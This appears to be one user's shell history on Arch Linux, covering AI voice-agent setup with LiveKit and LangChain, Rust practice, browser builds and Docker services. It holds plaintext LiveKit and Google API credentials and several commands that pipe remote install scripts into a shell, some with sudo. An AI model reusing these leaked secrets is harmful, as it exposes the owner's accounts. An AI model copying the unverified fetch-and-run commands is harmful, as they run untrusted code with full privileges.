+sudo pacman -S ncdu
+du -sh ~/.cache/* | sort-by size -r
+cls
+du ~/.cache/* | sort-by size -r
+^du -sh ~/.cache/*
+cls
+go clean -cache
+yay -Sc
+uv cache clean
+rm -rf ~/.cache/librewolf/* ~/.cache/qutebrowser/*
+cls
+ncdu / --exclude /media --exclude /run/timeshift
+cls
+exit
+cd /run/media/rhito/Abhishek1/arch/projects/pytest
+cls
+zed . 
+uv init 
+cls
+uv add numpy 
+cls
+uv run main.py
+cls
+cks
+uv run main.py
+cls
+uv run main.py
+uv add beautifulsoup4 requests
+cls
+clear 
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+cls
+uv run main.py
+yay -S handy-bin
+cl
+cls
+yay -Rn handy-bin 
+yay -S wispr-flow-appimage<\n># or<\n>paru -S wispr-flow-appimage
+cls
+sudo usermod -aG input rhito
+sudo udevadm control --reload-rules; sudo udevadm trigger
+btop 
+sudo btop 
+cls
+sudo btop 
+cls
+yay -S prism-launcher 
+yay -S prismlauncher 
+yay -S signal-desktop-beta
+cd Downloads/lvkit/
+zed . 
+bun init 
+cls
+curl -sSL https://get.livekit.io/cli | bash
+sudo curl -sSL https://get.livekit.io/cli | bash
+lk 
+cls
+lk cloud auth
+cls
+lk agent init my-agent --template agent-starter-node
+bun i 
+cl
+cls
+ze
+zed . 
+lk agent dev
+yay -S npm 
+cls
+lk agent dev
+cls
+lk agent start
+cls
+bun add @modelcontextprotocol/sdk zod
+cls
+agy 
+lk agent start
+bun i 
+cls
+lk agent start
+bun  add @livekit/agents-plugin-openai @modelcontextprotocol/sdk zod
+lk agent start
+cls
+lk agent start
+coderabbit 
+coderabbit --dir 
+coderabbit --dir .
+cls
+lk agent start
+cls
+lk agent start
+c.s
+cls
+uv init 
+cls
+lk app create \<\n>	--template agent-starter-python <my-app>; cd <my-app>
+lk app create --template agent-starter-python <my-app>
+lk app create --template agent-starter-python 
+cls
+uv add "livekit-agents[anam]~=1.8"
+cs
+cls
+lk start 
+lk agent console gemini_live_vision.py
+uv add "livekit-agents[google,images]" python-dotenv
+cls
+lk agent console gemini_live_vision.py
+lk agent console agent.py 
+lk agent console  /home/rhito/Downloads/JARVIS/jarvis/src/agent.py 
+cls
+lk agent dev 
+cls
+lk agent dev 
+cls
+pip install "livekit-agents[mcp]"
+uv add "livekit-agents[mcp]"
+cls
+bun i -g @agent-sh/computer-use-linux
+cls
+bun i -g @agent-sh/computer-use-linux
+cls
+computer-use-linux doctor | jq .readiness
+bun i -g @agent-sh/computer-use-linux
+computer-use-linux doctor | jq .readiness
+npm install -g @agent-sh/computer-use-linux
+cls
+bun add @agent-sh/computer-use-linux
+npx computer-use-linux doctor | jq .readiness
+bun pm untrusted<\n>bun update @agent-sh/computer-use-linux --force
+c;ss
+cls
+npx computer-use-linux doctor | jq .readiness
+https://gemini.google.com/app/4f6de2c699576d3c
+bun x --bun computer-use-linux doctor
+c;s
+cls
+bun update @agent-sh/computer-use-linux --force
+npx computer-use-linux doctor | jq .readiness
+cls
+npx computer-use-linux doctor | jq .readiness
+npm rebuild computer-use-linux
+npx computer-use-linux doctor | jq .readiness
+cl
+scl
+scls
+cls
+~/Downloads/JARVIS/jarvis> npx computer-use-linux doctor | jq .readiness<\n>npm notice run npx<\n>npm notice run 'computer-use-linux' doctor<\n>computer-use-linux binary not found: /home/rhito/Downloads/JARVIS/jarvis/node_modules/@agent-sh/computer-use-linux/npm/bin/computer-use-linux-linux-x64<\n>Reinstall the package, run `npm rebuild computer-use-linux`, or set COMPUTER_USE_LINUX_BIN.<\n>~/Downloads/JARVIS/jarvis> npm rebuild computer-use-linux<\n>npm warn rebuild 1 package had install scripts blocked because they are not covered by allowScripts. Run `npm install-scripts ls` to review.<\n>rebuilt dependencies successfully<\n>~/Downloads/JARVIS/jarvis> npx computer-use-linux doctor | jq .readiness<\n>npm notice run npx<\n>npm notice run 'computer-use-linux' doctor<\n>computer-use-linux binary not found: /home/rhito/Downloads/JARVIS/jarvis/node_modules/@agent-sh/computer-use-linux/npm/bin/computer-use-linux-linux-x64<\n>Reinstall the package, run `npm rebuild computer-use-linux`, or set COMPUTER_USE_LINUX_BIN.<\n>~/Downloads/JARVIS/jarvis><\n><\n><\n><\n><\n><\n><\n><\n>
+cls
+bun remove @agent-sh/computer-use-linux<\n>bun remove -g @agent-sh/computer-use-linux
+cls
+npm cache clean --force<\n>Remove-Item -Recurse -Force ~/.npm/_npx -ErrorAction SilentlyContinue
+cls
+npm cache clean --force<\n>Remove-Item -Recurse -Force ~/.npm/_npx -ErrorAction SilentlyContinue
+rm -rf ~/.npm/_npx -ErrorAction SilentlyContinue
+rm -rf ~/.npm/_npx SilentlyContinue
+rm -rf ~/.npm/_npx node_modules lockb
+cls
+bun i 
+cls
+bun add --trust @agent-sh/computer-use-linux
+npx computer-use-linux doctor | jq .readiness
+cls
+sudo pacman -S --needed wtype ydotool xdg-desktop-portal-hyprland
+sudo systemctl enable --now ydotoold
+sudo usermod -aG input $USER
+sudo usermod -aG input $env.USER
+cls
+sudo usermod -aG input $USER
+ydotoold &
+npx computer-use-linux doctor | jq .readiness
+cd jarvis 
+cls
+npx computer-use-linux doctor | jq .readiness
+sudo ydotoold &
+cls
+echo 'KERNEL=="uinput", GROUP="input", MODE="0660"' | sudo tee /etc/udev/rules.d/80-uinput.rules<\n>sudo udevadm control --reload-rules<\n>sudo udevadm trigger
+cls
+npx computer-use-linux doctor | jq .readiness
+cls
+lk agent dev 
+uv run main.py console 
+uv run agent.py console 
+cd src 
+cls
+uv run agent.py console 
+cls
+uv run agent.py console 
+cls
+lk agent start
+cls
+lk agent start
+cd ..
+cs
+cls
+cd ..
+lk agent start agent.py
+tree 
+tui tree
+yay -S tree 
+cls
+lk agent start agent.py
+cls
+tree 
+cla
+cls
+lk agent start agent.py
+cd jarvis
+cls
+cd jarvis
+lk agent start src/agent.py
+uv run python src/agent.py dev
+cls
+uv run python src/agent.py dev
+lk agent dev 
+lk agent dev  /home/rhito/Downloads/JARVIS/jarvis/src/agent.py 
+back (most recent call last):<\n>  File "/home/rhito/Downloads/JARVIS/jarvis/.venv/lib/python3.14/site-packages/livekit/agents/cli/cli.py", line 395, in _worker_run<\n>    await server.run(devmode=devmode, unregistered=False)<\n>  File "/home/rhito/Downloads/JARVIS/jarvis/.venv/lib/python3.14/site-packages/livekit/agents/worker.py", line 681, in run<\n>    raise ValueError("ws_url is required, or set LIVEKIT_URL environment variable")<\n>ValueError: ws_url is required, or set LIVEKIT_URL environment variable<\n>~/Downloads/JARVIS/jarvis> lk agent dev<\n>no agent entrypoint found, checked:<\n>  - /home/rhito/Downloads/JARVIS/jarvis/main.ts<\n>  - /home/rhito/Downloads/JARVIS/jarvis/src/main.js<\n>  - /home/rhito/Downloads/JARVIS/jarvis/src/main.ts<\n>  - /home/rhito/Downloads/JARVIS/jarvis/src/main.js<\n><\n>Make sure you are running this command from a directory containing a LiveKit agent.<\n>Specify the entrypoint file as a positional argument, e.g.: lk agent dev main.ts<\n>~/Downloads/JARVIS/jarvis> lk agent dev  /home/rhito/Downloads/JARVIS/jarvis/src/agent.py<\n>Using project [test]<\n>Detected Node.js agent (src/agent.py in /home/rhito/Downloads/JARVIS/jarvis)<\n>@livekit/agents not found; install dependencies and make sure this is a LiveKit agent project<\n>~/Downloads/JARVIS/jarvis><\n>
+c;s
+cls
+lk agent dev src/agent.py
+cd src 
+lk agent dev src/agent.py
+lk agent dev agent.py
+cd ../../..
+cls
+cd JARVIS/
+cls
+lk agent dev 
+cd jarvis
+cls
+lk agent dev 
+lk agent dev -h 
+lk -h 
+lk agent start 
+cls
+cd ...
+cd JARVIS/src/
+cs
+cls
+lk agent start 
+cd jarvis/
+cls
+lk agent start 
+uvcls
+cd .. 
+c;s
+cls
+uv add "livekit-agents"
+cd  /home/rhito/Downloads/JARVIS 
+cls
+uv add "livekit-agents"
+cs
+cls
+uv add python-dotenv
+uv pip install python-dotenv
+cl
+cls
+cd src 
+uv run agent.py 
+lk agent start 
+uv pip install 'livekit-agents[mcp]'
+lk agent start 
+pip install livekit-plugins-ai-coustics
+uv pip install livekit-plugins-ai-coustics
+pip install livekit-plugins-ai-coustics
+lk agent start 
+pip install livekit-plugins-google
+uv pip install livekit-plugins-google
+lk agent start 
+c;s
+lk agent dev 
+cls
+lk agent dev 
+cls
+lk agent dev 
+cls
+lk agent dev 
+cls
+lk agent dev 
+cls
+lk agent dev 
+cls
+$env.LIVEKIT_API_KEY = "APIsVPzxs3sJuQG"<\n>$env.LIVEKIT_API_SECRET = "gLJ4C4YCRn61DOEAkqTUxk1PGKdyrgIwdBlFpFl2GFG"<\n>$env.LIVEKIT_URL = "wss://test-mx22i5a1.livekit.cloud"<\n>$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"
+cls
+lk agent dev 
+cls
+ping google.com
+cls
+ping google.com
+overlay use /home/rhito/Downloads/JARVIS/.venv/bin/activate.nu
+l
+cl
+overlay use /home/rhito/Downloads/JARVIS/.venv/bin/activate.nu
+uv init 
+cs
+cls
+uv 
+clls
+cls
+uv add -r 
+uv add -r  /home/rhito/Downloads/Test/requirements.txt 
+uv pip install -r  /home/rhito/Downloads/Test/requirements.txt 
+cls
+overlay use /home/rhito/Downloads/Test/.venv/bin/activate.nu
+cls
+uv add "livekit-agents[langchain]~=1.8"
+uv pip install -r  /home/rhito/Downloads/Test/requirements.txt 
+cls
+uv pip install -r  /home/rhito/Downloads/Test/requirements.txt 
+cls
+lk agent dev 
+cd  /home/rhito/Downloads/Test/src 
+lk agent dev 
+cls
+lk agent dev 
+cls
+uv pip install -r  /home/rhito/Downloads/Test/requirements.txt 
+cls
+lk agent dev 
+cls
+lk agent dev 
+cls
+uv pip install langchain-groq
+cls
+overlay use /home/rhito/Downloads/Test/.venv/bin/activate.nu
+uv pip install langchain-groq
+lk agent dev 
+cls
+lk agent dev 
+cls
+overlay use /home/rhito/Downloads/Test/.venv/bin/activate.nu
+git clone https://github.com/livekit-examples/agent-starter-react.git
+cd agent-starter-react/; bun dev 
+cd agent-starter-react/; bun dev
+bun dev 
+cls
+overlay use /home/rhito/Downloads/Test/.venv/bin/activate.nu
+bun i 
+overlay use /home/rhito/Downloads/Test/.venv/bin/activate.nu
+pip install "langchain[mcp]"
+uv pip install "langchain[mcp]"
+cd .. 
+cd  /home/rhito/Downloads/Test/src 
+cks
+cs
+cls
+cd .. 
+cls
+uv pip install "langchain[mcp]"
+c
+cls
+git clone https://github.com/stefanoamorelli/hyprmcp.git<\n>cd hyprmcp
+echo $HYPRLAND_INSTANCE_SIGNATURE
+echo $env.HYPRLAND_INSTANCE_SIGNATURE
+cls
+tree 
+cd ..
+ls
+cls
+treee
+cls
+tree
+cls
+efb50993780079460b0cbed1363e2166a2de1d9f_1791368374_1075919079
+uv add langchain-google-genai
+uv pip install langchain-google-genai
+cls
+cks
+cls
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"<\n>uv run python src/agent.py
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"<\n>uv run src/agent.py
+tree 
+cls
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"<\n>python src/agent.py
+source ./venv/bin/activate 
+cls
+uv pip install langchain-mcp-adapters langchain-google-genai
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"<\n>./.venv/bin/python src/agent.py
+cls
+overlay use .venv/bin/activate.nu
+uv run  /home/rhito/Downloads/Test/src/agent.py 
+uv init
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+uv add langchain-mcp-adapters langchain-google-genai
+cs
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+uv add langchain
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+hyprctl 
+hyprctl activewindow
+hyprctl activewindow 3 
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"
+uv run  /home/rhito/fah/src/fah/agent.py 
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+cs
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+cls
+uv run  /home/rhito/fah/src/fah/agent.py 
+$env.GOOGLE_API_KEY = "AQ.Ab8RN6LkSQITUw_DImfiEo4LxKT-Ml8K1s4ReaJR82eRJpdFmg"; uv run  /home/rhito/fah/src/fah/agent.py
+cls
+pi 
+cls
+pi install npm:pi-antigravity
+pi 
+cls
+pi 
+cls
+pi 
+cls
+pi pi 
+pi 
+cls
+cd ~/.pi/
+cls
+zed . 
+pi 
+cls
+pi
+cls
+pi
+cls
+pi
+pi 
+cd ..
+rm -rf .pi
+cks
+curl -fsSL https://pi.dev/install.sh | sh
+pi install npm:pi-mcp-extension
+pi install npm:pi-antigravity
+pi
+pi mcp list
+cls
+pi
+cls
+pi
+c.s
+cls
+pi
+cls
+pi 
+pi
+cs
+cls
+pi
+cls; pi install npm:pi-timestamps; pi 
+cls
+cls; pi 
+cl
+sc;s
+cls
+cls; pi 
+cls
+cls; pi 
+cls
+cls; pi 
+cls
+cls; pi 
+cls
+cls; pi 
+cls
+cls; pi 
+cl
+cls; pi 
+cls
+cd ~/.gemini/config/
+zed . 
+npm install -g @agent-sh/computer-use-linux<\n>computer-use-linux doctor | jq .readiness
+sudo su 
+sudo npm uninstall -g @agent-sh/computer-use-linux computer-use-linux && sudo rm -rf /usr/lib/node_modules/@agent-sh/computer-use-linux && sudo rm -f $(which computer-use-linux)
+sudo npm uninstall -g @agent-sh/computer-use-linux computer-use-linux; sudo rm -rf /usr/lib/node_modules/@agent-sh/computer-use-linux; sudo rm -f $env.(which computer-use-linux)
+cs
+cls
+sudo npm uninstall -g @agent-sh/computer-use-linux computer-use-linux; sudo rm -rf /usr/lib/node_modules/@agent-sh/computer-use-linux; sudo rm -f /usr/bin/computer-use-linux /usr/local/bin/computer-use-linux
+npm install -g @agent-sh/computer-use-linux<\n>computer-use-linux doctor | jq .readiness
+computer-use-linux doctor | jq .readiness
+sudo su 
+cls
+computer-use-linux setup_accessibility
+sudo pacman -S xdg-desktop-portal xdg-desktop-portal-hyprland grim slurp
+systemctl --user restart xdg-desktop-portal-hyprland<\n>systemctl --user restart xdg-desktop-portal
+computer-use-linux setup
+computer-use-linux doctor | jq .readiness
+cls
+computer-use-linux screenshot
+computer-use-linux 
+computer-use-linux mcp 
+pii 
+pi
+cls
+pi
+cls
+pi
+cls
+# Clone the repository<\n>git clone https://github.com/yourusername/helium-mcp.git<\n>cd helium-mcp<\n><\n># Create virtual environment<\n>python -m venv venv<\n>source venv/bin/activate  # On Windows: venv\Scripts\activate<\n><\n># Install dependencies<\n>pip install -e .
+~> # Clone the repository<\n>git clone https://github.com/yourusername/helium-mcp.git<\n>cd helium-mcp
+<\n>git clone https://github.com/yourusername/helium-mcp.git<\n>cd helium-mcp
+cls
+https://github.com/bababooyii/HELIUM-BROWSER-MCP.git
+cd Downloads/
+git clone https://github.com/bababooyii/HELIUM-BROWSER-MCP.git
+cd https://github.com/bababooyii/HELIUM-BROWSER-MCP.git
+cd HELIUM-BROWSER-MCP/
+cls
+uv venv 
+overlay use .venv/bin/activate.nu
+cls
+uv pip install -e 
+uv pip install -e .
+cls
+helium --remote-debugging-port=9222
+cls
+helium-browser --remote-debugging-port=9222
+pii 
+pi 
+cls
+pi 
+cls
+pi 
+cls
+pi 
+cls
+pi 
+cls
+pi 
+cls
+zed /home/rhito/antigravity/splendid-franklin
+cargo runn 
+cargo run
+cd gpui_preview/
+cls
+cd gpui_preview/; cargo check 
+cargo run
+cls
+cs
+cls
+cargo run
+cls
+zed .
+pwd 
+zed /home/rhito/antigravity/splendid-franklin/gpui_preview
+cargo run
+cls
+cargo run
+cls
+cargo run
+zed cd /home/rhito/antigravity/splendid-franklin/galileo_kolkata;zed .<\n>cargo run
+cargo run 
+cls
+cargo run 
+cls
+cargo run 
+cls
+cargo run 
+cd /home/rhito/antigravity/splendid-franklin/
+ls
+rustup
+cargo
+cls
+cargo init 
+cls
+cargo run  /home/rhito/rust/src/main.rs 
+rustc 
+cls
+./home/rhito/rust/target/debug/rust 
+cls
+home/rhito/rust/target/debug/rust 
+/home/rhito/rust/target/debug/rust 
+cls
+/home/rhito/rust/target/debug/rust 
+cls
+yay -S antigravity-ide
+rustc 
+clippy
+cl
+cls
+curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh
+clippy 
+cls
+rustc main.rs 
+ls
+cd src 
+rustc main.rs 
+cargo run  /home/rhito/rust/src/main.rs 
+cls
+cargo build 
+cls
+./home/rhito/rust/target/debug/rust 
+/home/rhito/rust/target/debug/rust 
+'/home/rhito/rust/src/main'
+/home/rhito/rust/src/main
+cls
+agy 
+cl
+cls
+cargo run 
+cargo build 
+cargo fix --bin "rust" -p rust
+cls
+cargo build 
+/
+cd ! 
+cd !.
+cd  /home/rhito/rust 
+cls
+cd src 
+cd .. 
+cls
+cargo build 
+cls
+/home/rhito/rust/src/main
+cls
+cargo build 
+cargo runn 
+cargo --list 
+cargo clippy 
+cargo run 
+cls
+cargo run 
+cls
+rustc main.rs 
+cd src 
+cls
+rustc main.rs 
+c;s
+cls
+rustc main.rs 
+cls
+rustc main.rs 
+cls
+rustc main.rs 
+cls
+cargo run 
+cls
+curl -fsSL "https://raw.githubusercontent.com/Alishahryar1/free-claude-code/main/scripts/install.sh" | sh
+fcc-server 
+hermes 
+hermes plugins install jaeyeopme/antigravity-provider --enable
+hermes agy login --no-keychain
+hermes model 
+hermes 
+cls
+exit 
+exit 
+exit
+docker 
+systemctl start docker 
+cls
+docker run -d \<\n>  -p 7476:7476 \<\n>  -v $(pwd)/config:/config \<\n>  ghcr.io/autobrr/qui:latest
+cls
+cs
+cls
+docker run -d -p 7476:7476 -v $"($env.PWD)/config:/config" ghcr.io/autobrr/qui:latest
+cls
+docker ps 
+systemctl stop docker 
+cargo build --release 
+cargo build guess.rs --release 
+cd src 
+cls
+cargo build guess.rs --release 
+cargo build --release 
+cls
+cargo build --release 
+cls
+cargo build --release 
+cls
+pip install colorama 
+uv pip install colorama 
+uv venv 
+cls
+uv run main.py
+cd .. 
+cls
+uv run main.py
+cls
+clear 
+cls
+cargo build --release 
+cls
+pwd
+cls
+cargo build --release 
+cls
+exit
+ls
+btop 
+cls
+cd Downloads/
+ls
+cl
+cls
+zip 
+unzip 
+unzip /home/rhito/Downloads/TradingView_Premium_Desktop.zip
+cls
+unzip /home/rhito/Downloads/TradingView_Premium_Desktop.zip
+rf -rf /home/rhito/Downloads/TradingView_Premium_Desktop.zip
+rf /home/rhito/Downloads/TradingView_Premium_Desktop.zip
+rm /home/rhito/Downloads/TradingView_Premium_Desktop.zip
+cls
+unzip -P github TradingView_Premium_Desktop_\(password_github\).zip
+la 
+ls -la 
+cls
+unzip -P github "TradingView_Premium_Desktop_(password_github).zip"
+cl
+cls; ls 
+yay -S winrar 
+sudo pacman -S unrar
+c;s
+cls; ls 
+cargo run main.rs 
+cls
+cargo run main.rs 
+cls
+exit
+ls
+cls
+btop 
+cls
+exit
+rustc main.rs 
+cargo run main.rs 
+cargo add anyhow
+cls
+cargo run main.rs 
+c
+cls
+claude 
+git clone https://github.com/codeaashu/claude-code.git "$HOME/claude-code"
+cls
+yay -S helium-browser-beta-bin
+yay -S helium-browser-beta-bin -y 
+exit
+magick -size 1920x1080 xc:black ~/.config/hypr/wallpapers/default.png<\n>kill-p hyprpaper<\n>hyprpaper &
+magick -size 1920x1080 xc:black ~/.config/hypr/wallpapers/default.png
+magick -size 1920x1080 xc:black ~/.config/hypr/wallpapers/default.png<\n>kill hyprpaper
+sudo reboot 
+btop 
+spf 
+npx rea-agents setup 
+npx rea-agents setup --dry0run 
+npx rea-agents setup --dry-run 
+chmod +x ida-free-pc_linux.run   # (or your installer filename)
+npm install --global rea-agents<\n>rea --help
+sudo s 
+sudo su 
+cls
+rea 
+cls
+hopper 
+yay -S hopper 
+agy 
+yay -Rn whispr-flow
+yay -Rn whispr-flow-bin
+clss
+c;s
+cls
+ls
+yay -Rns wispr-flow-appimage
+zed /home/rhito/Downloads/wispr-flow-source/app
+bun 
+yarn build 
+cd ..
+ls
+zed .
+~/Downloads/wispr-flow-source/dist/WisprFlow-linux-x86_64.AppImage
+cargo run main.rs 
+cls
+time
+yay -S time 
+cs
+time
+cls
+time cargo run main.rs 
+cargo build --release 
+cls
+cargo build --release 
+cls
+time  /home/rhito/rust/target/release/rust 
+time python 
+time python main.py
+cls
+time python main.py
+time  /home/rhito/rust/target/release/rust 
+cls
+fastfetch
+fetch
+yay -S fastfetch
+fastfetch
+cargo add serde 
+cargo add reqwest serde_json colored 
+cls
+git clone https://github.com/rust-lang/rustlings.git
+cd rustlings/
+zed .
+cargo run  /home/rhito/rustlings/exercises/00_intro/intro2.rs 
+rustc  /home/rhito/rustlings/exercises/01_variables/variables4.rs 
+cls
+rustc  /home/rhito/rustlings/exercises/01_variables/variables5.rs 
+cls
+ls
+exit
+rustc /home/rhito/rustlings/exercises/02_functions/functions5.rs 
+rustc /home/rhito/rustlings/exercises/03_if/if2.rs 
+cls
+rustc /home/rhito/rustlings/exercises/03_if/if2.rs 
+cls
+pi 
+cs
+cls
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics1.rs 
+cls
+rustc  /home/rhito/rustlings/exercises/08_enums/enums1.rs 
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics1.rs 
+cs
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics1.rs 
+cls
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics1.rs 
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics3.rs 
+cls
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics3.rs 
+cls
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics4.rs 
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics55.rs 
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics5.rs 
+cls
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics5.rs 
+git clone https://github.com/imputnet/helium-linux.git
+cd helium-linux/
+cs
+cls
+zed . 
+rm -rf helium-linux/
+cls
+git clone https://github.com/imputnet/helium.git
+cd helium/; zed . 
+sudo pacman -S --needed --noconfirm clang lld ninja gn nss cups libdrm alsa-lib xdg-utils gtk3 pciutils mesa libpulse gperf python-httplib2 python-requests ccache libva libva-utils
+git clone https://github.com/imputnet/helium-linux.git
+cls
+cls
+ls 
+cd helium/
+ls
+cd .. 
+pwd 
+cd he
+cd helium/ 
+mv helium-linux/ /home/rhito
+cl
+cls
+zed /home/rhito/helium-linux
+ls
+rmdir helium-linux/
+cl
+cls
+rm -rf helium-linux/
+cls
+ls
+git clone --recursive https://codeberg.org/librewolf/source.git librewolf-source ; Set-Location librewolf-source
+cd librewolf-source ; make dir
+cls
+ls | where type == dir and name =~ '^librewolf-'
+cd (ls | where type == dir and name =~ '^librewolf-' | get name.0)
+ls
+cls
+make bootstrap; make build ; make package
+cls
+cd . 
+cd .. 
+cls
+ls
+cs
+cls
+ze d. 
+zed . 
+make bootstrap; make build ; make package
+rm -rf librewolf-source/
+cls
+git clone --recursive https://github.com/hyprwm/Hyprland.git ; cd Hyprland
+ls
+zed . 
+ls
+cd Hyprland/
+cls
+zed . 
+ls
+cls
+cd /.config
+cd home 
+ls
+cd ..
+cd home 
+cd /.config
+cd rhito
+cd /.config/
+cls
+/.config 
+ls
+cls
+cd .config/
+cd quickshell/ 
+zed . 
+c;s
+hopper  
+cargo run  /home/rhito/rust/src/lib.rs 
+c
+cls
+cargo run  /home/rhito/rust/src/lib.rs 
+cs
+c;
+sc;
+cls
+c;s
+cl
+cls
+cmatrix 
+yay -S cmatrix 
+cmatrix -a
+matrix
+rustc  /home/rhito/rustlings/exercises/06_move_semantics/move_semantics2.rs 
+ls
+cls
+yay -s neo-vim 
+yay -Sneo-vim 
+yay -S neo-vim 
+yay -S nvim 
+nvim 
+cls
+pwd
+pi 
+pi -c 
+ncim 
+nvim 
+cls
+git clone https://github.com/NvChad/NvChad ~/.config/nvim --depth 1
+cl
+cls
+rm -rf ~/.local/share/nvim/
+cls
+nvim 
+git clone https://github.com/NvChad/NvChad ~/.config/nvim --depth 1
+rm -rf ~/.config/nvim 
+cls
+git clone https://github.com/NvChad/starter ~/.config/nvim && nvim   
+git clone https://github.com/NvChad/starter ~/.config/nvim; nvim   
+cls
+pwd 
+nvim /home/rhito/rustlings
+cls
+nvim 
+nvim /home/rhito/rustlings
+cls
+nvim 
+cd Downloads/o
+cd Downloads/O
+nvim . 
+nvim . \
+nvim /home/rhito/rustlings
+cd .config/
+ncim 
+nvim 
+cd nvim 
+zed . 
+curl -fsSL https://get.tomsparkbox.com/install.sh | sudo bash
+sudo curl -fsSL https://get.tomsparkbox.com/install.sh 
+curl -fsSL https://get.tomsparkbox.com/install.sh | sudo bash
+# Fetch the installer and review it before running<\n>curl -fsSL https://get.tomsparkbox.com/install.sh -o install.sh<\n>less install.sh<\n><\n># Verify it against the signed release (same check the installer<\n># does internally — rejects tampered copies):<\n>curl -fsSL https://get.tomsparkbox.com/install.sh.sig -o install.sh.sig<\n><\n># Run it once you're satisfied<\n>sudo bash install.sh
+curl -fsSL https://get.tomsparkbox.com/install.sh -o install.sh
+less install.sh<\n>
+curl -fsSL https://get.tomsparkbox.com/install.sh.sig -o install.sh.sig<\n>
+sudo bash install.sh<\n>
+docker ps 
+sudo bash install.sh<\n>
+docker ps 
+docker stop jellyfin<\n>docker rm jellyfin<\n>sudo sparkbox up
+docker ps 
+cls
+docker logs sb-dashboard
+sudo cat /opt/sparkbox/state/authelia-admin-password.txt
+sudo cat /opt/sparkbox/state/npm-admin-password.txt
+sudo cat /opt/sparkbox/state/portainer-admin-password.txt
+cls
+sudo sparkbox bootstrap-token
+systemctl stop docker 
+docker ps 
+killall docker 
+docker ps 
+sudo bash install.sh<\n>
+docker ps 
+sudo sparkbox up
+docker image prune -a
+cls
+sudo nano /opt/sparkbox/state/modules.conf
+sudo nvim /opt/sparkbox/state/modules.conf
+sudo nano /opt/sparkbox/state/modules.conf
+sudo nvim /opt/sparkbox/state/modules.conf
+cls
+sudo sparkbox up
+cls
+sudo sparkbox up
+sudo sparkbox dow
+zed /opt/sparkbox/.env
+sudo sparkbox restart
+cls
+docker ps
+cls
+sudo nano /opt/sparkbox/dummy-vpn.conf
+cls
+sudo sparkbox restart
+sudo rm -f /opt/sparkbox/state/lock /opt/sparkbox/state/*.lock
+sudo docker restart sb-dashboard
+sudo nano /opt/sparkbox/.env
+cls
+docker ps
+sudo docker restart sb-dashboard
+cls
+git clone https://github.com/Prowlarr/Prowlarr.git
+cd Prowlarr/
+zed . 
+cd src; touch lib.rs
+cargo install cargo-modules 
+cargo install cargo-modules
+cls
+sudo systemctl disable docker 
+sudo systemctl stop docker
+cls
+spf 
+spf -h 
+spf -c 
+spf --config-file 
+spf -pl 
+spf pl 
+zed /home/rhito/.config/superfile/config.toml
+yay -S exiftool
+zed /home/rhito/.config/superfile/config.toml
+find . -maxdepth 1 -type f | wc -l
+cls
+ls | where type == file | length
+ls | length
+ls
+cls
+ls **/* | where type == file | length
+c;s
+ls **/* | where type == file | length
+tree 
+cls
